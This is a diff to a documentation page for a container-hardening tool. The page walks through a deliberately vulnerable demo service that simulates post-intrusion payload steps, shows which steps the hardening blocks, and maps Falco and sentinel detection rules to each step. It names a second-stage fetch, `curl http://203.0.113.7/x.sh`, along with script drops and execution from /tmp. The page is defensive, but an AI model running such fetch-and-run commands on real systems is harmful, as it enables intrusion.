@@ -2,19 +2,23 @@
 
 [日本語](detection-demo.ja.md)
 
-This page shows HardBase defending a service that is **deliberately vulnerable**. We simulate
-what an attacker's payload does *after* a buffer-overflow / RCE inside the service, and we
-capture what the hardening blocks and what the monitor reports. Every log below is real output
+This page shows HardBase defending a service that is **deliberately vulnerable**, and
+captures what the hardening blocks and what the monitor reports. Every log below is real output
 captured in this repository.
 
-> The vulnerable service is a throwaway demo built only for this test. It is **not** part of
+> **What we actually did.** We did *not* write or run a real buffer-overflow exploit. We built
+> a throwaway service with an HTTP endpoint that, when called, performs the moves an attacker's
+> payload would run *after* a memory-corruption RCE (fetch a second stage with `curl`, drop and
+> run a script with `echo`). The point of the test is the defense and detection of that
+> post-intrusion behavior, not the exploitation step. The vulnerable service is **not** part of
 > the shipped images — a HardBase product repository should never contain a service with an
 > intentional command-execution endpoint.
 
 ## The scenario
 
-An attacker has found a memory-corruption bug in a web service and achieved RCE. Their payload
-now tries the usual post-exploitation moves:
+Assume an attacker has already achieved RCE through a memory-corruption bug (the step we do not
+reproduce). Their payload now tries the usual post-exploitation moves, which our endpoint
+performs directly:
 
 1. **Download a second stage** — `curl http://203.0.113.7/x.sh` (and fall back to `/bin/sh`).
 2. **Drop code to disk and run it** — `echo` a script to `/app`, `/etc`, then `/tmp`, and
@@ -51,53 +55,95 @@ persisted, nothing executed.
 
 ## What the monitor reports
 
-### sentinel (always on, no kernel support needed)
+There are two monitoring layers, and it matters which one sees which step:
 
-`sentinel` watches the Docker event stream through the read-only socket proxy. It reports an
-`exec` into any HardBase container at `high` severity — the attempt is logged even though the
-container has no shell for it to land in. Real events captured while probing the demo:
+- **sentinel** reads the **Docker event stream** (through the read-only socket proxy). It sees
+  operations on the Docker API — `docker exec`, `docker run` — but **not** what happens inside a
+  running process.
+- **Falco** reads the **kernel syscall stream**. It is the only layer that sees the
+  in-container payload steps (the `execve`/`open` calls the service process makes).
 
-```json
-{"time":"...","type":"detection.container_exec","severity":"high","source":"docker",
- "rule":"exec-into-container","message":"Unexpected exec into a HardBase container: vuln-demo",
- "container":{"name":"vuln-demo","image":"hardbase/vuln-demo:dev"},"process":{"cmdline":"/bin/sh "}}
-{"time":"...","type":"detection.container_exec","severity":"high","source":"docker",
- "rule":"exec-into-container","container":{"name":"vuln-demo"},"process":{"cmdline":"/tmp/x.sh "}}
-```
+### Covered per step
 
-The same, captured live against the full-stack example — an operator tries a shell, then
-`curl`, then starts an image with its hardening removed, and each attempt appears in the
-`sentinel` stream:
+Legend: **confirmed live** = the event was actually captured in this test; **rule-validated**
+= the rule that catches it is present and loads, but no live alert was captured here because
+Falco's eBPF probe could not start in this environment (see the note below).
 
-![sentinel reporting exec attempts and a hardening violation in real time](assets/demo.gif)
+| Step the payload ran | Blocked by | Rule that reports it | Layer | Status in this test |
+| --- | --- | --- | --- | --- |
+| `exec curl …` (failed) | no `curl` in image | `HardBase Failed Exec` (error) | Falco | rule-validated |
+| `exec /bin/sh …` (failed) | no shell in image | `HardBase Failed Exec` (error) | Falco | rule-validated |
+| write `/app/x.sh` (failed) | read-only root | `HardBase Denied Write` (warning) | Falco | rule-validated |
+| write `/etc/x.sh` (failed) | read-only root | `HardBase Denied Write` (warning) | Falco | rule-validated |
+| write `/tmp/x.sh` (succeeded) | — `/tmp` is allowed | *no alert — by design* (`/tmp` is in `writable`) | — | n/a |
+| `exec /tmp/x.sh` (failed) | `/tmp` is `noexec` | `HardBase Failed Exec` (error) | Falco | rule-validated |
 
-Starting a HardBase image with its hardening removed is reported too:
+Notes on the mapping:
 
-```json
-{"type":"detection.hardening_violation","severity":"high","source":"docker",
- "container":{"name":"demo-violation"},
- "details":{"violations":"rootfs_writable,runs_as_root,no_new_privileges_missing"}}
-```
+- A **blocked `execve`** (no `curl`, no shell, or `noexec` on `/tmp`) is caught by
+  `HardBase Failed Exec`, which keys on a failed `execve` (`evt.rawres < 0`). The critical
+  `HardBase Fileless Or Tmp Execution` rule fires only on a **successful** execution from
+  `/tmp`; here the attempt failed, so `Failed Exec` is the rule that applies.
+- A **write refused by the read-only filesystem** is now caught by the new `HardBase Denied
+  Write` rule (`open` for write that fails with `EROFS`). Without it there is no alert, because
+  the default `Unexpected File Write` rule matches only **successful** writes to a disallowed
+  path (its `open_write` macro requires a valid file descriptor). So this step was previously
+  "blocked but silent"; the new rule makes the blocked attempt visible.
 
-### Falco (optional, catches the *in-container* attempts)
-
-The steps above happen **inside** the service process, so the Docker event stream does not see
-them — that is Falco's job. The rules that match this attack are generated from `policy.yaml`
-and shipped in [`policies/falco/hardbase_rules.yaml`](../policies/falco/hardbase_rules.yaml):
-
-| Attacker step | Falco rule | Severity |
-| --- | --- | --- |
-| failed `execve` of `curl` / `/bin/sh` | `HardBase Failed Exec` | error |
-| executing a file from `/tmp` | `HardBase Fileless Or Tmp Execution` | critical |
-| a write outside `writable` paths | `HardBase <svc> Unexpected File Write` | error |
-| a connection outside `egress` | `HardBase <svc> Unexpected Egress` | critical |
-
-The rules load cleanly alongside Falco's default rule set:
+These rules are generated from / shipped in
+[`policies/falco/hardbase_rules.yaml`](../policies/falco/hardbase_rules.yaml), and they load
+cleanly alongside Falco's default rule set:
 
 ```text
 /etc/falco/rules.d/hardbase_rules.yaml | schema validation: ok
 /etc/falco/rules.d/hardbase_rules.yaml: Ok, with warnings
 ```
+
+### sentinel events that *were* captured live
+
+The payload steps above are in-container, so sentinel does not see them. What sentinel **did**
+report live, from the Docker event stream, were **separate host-side probes** — an operator
+with Docker access running `docker exec` and `docker run`. These fire even though the command
+fails for lack of a shell or `curl`, because sentinel sees the Docker API call, not the result:
+
+```json
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
+{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
+ "container":{"name":"vuln-demo"},"process":{"cmdline":"/tmp/x.sh "}}
+{"type":"detection.hardening_violation","severity":"high","source":"docker",
+ "container":{"name":"demo-violation"},
+ "details":{"violations":"rootfs_writable,runs_as_root,no_new_privileges_missing"}}
+```
+
+Captured live against the full-stack example — an operator tries a shell, then `curl` (both via
+`docker exec`), then starts an image with its hardening removed, and each appears in the
+`sentinel` stream:
+
+![sentinel reporting docker exec attempts and a hardening violation in real time](assets/demo.gif)
+
+So: the `high` sentinel alerts correspond to **host-side `docker exec` / `docker run`**, not to
+the in-container payload. Detecting the in-container steps is Falco's job (table above).
+
+## Where the detections go: your SIEM
+
+Every detection — sentinel's own and Falco's — leaves through sentinel and reaches the same
+destinations:
+
+```text
+Falco (in-container)  --HTTP POST-->  sentinel:2801/falco
+sentinel (Docker events) ------------>  sentinel
+                                          |  normalises to one OCSF-style event
+                                          +--> stdout (JSON Lines)
+                                          +--> syslog  (RFC 5424: udp / tcp / tls)
+                                          +--> webhook (raw JSON or Splunk HEC)
+```
+
+Falco posts its alerts to sentinel, which re-emits them as `detection.runtime` and fans them out
+to every configured output at once, with `MIN_SEVERITY` filtering. Configure the destinations in
+`.env` (`SYSLOG_ADDR`, `WEBHOOK_URL` / `WEBHOOK_AUTH` / `WEBHOOK_FORMAT`, `MIN_SEVERITY`). The
+transport is verified by `make test-logging`, which confirms `detection.*` events arrive over
+both syslog (TCP) and the webhook.
 
 ## Honest note on the test environment
 
@@ -113,13 +159,15 @@ Error: unable to configure the libpman state.
 
 So, in this environment:
 
-- **Live-tested:** the hardening outcomes above, and the `sentinel` `detection.container_exec`
+- **Confirmed live:** the hardening outcomes above, and the `sentinel` `detection.container_exec`
   and `detection.hardening_violation` events (these come from the Docker event stream and need
   no eBPF).
-- **Load-validated only:** the Falco rules that catch the in-container `curl`/`sh`/`/tmp`
-  attempts. Their syntax and loading are verified, but capturing live Falco alerts for this
-  attack needs a regular Linux host with eBPF/BTF (kernel 5.8+) and permission to run a
-  privileged container, where `docker compose --profile falco up -d` enables them.
+- **Rule-validated only:** every Falco rule in the per-step table — `HardBase Failed Exec` and
+  the new `HardBase Denied Write`. Their syntax and loading are verified, but capturing a live
+  Falco alert for the in-container steps needs a regular Linux host with eBPF/BTF (kernel 5.8+)
+  and permission to run a privileged container, where `docker compose --profile falco up -d`
+  enables them. We have not observed these rules fire on live traffic; the table marks them
+  accordingly.
 
 ## Reproduce it
 
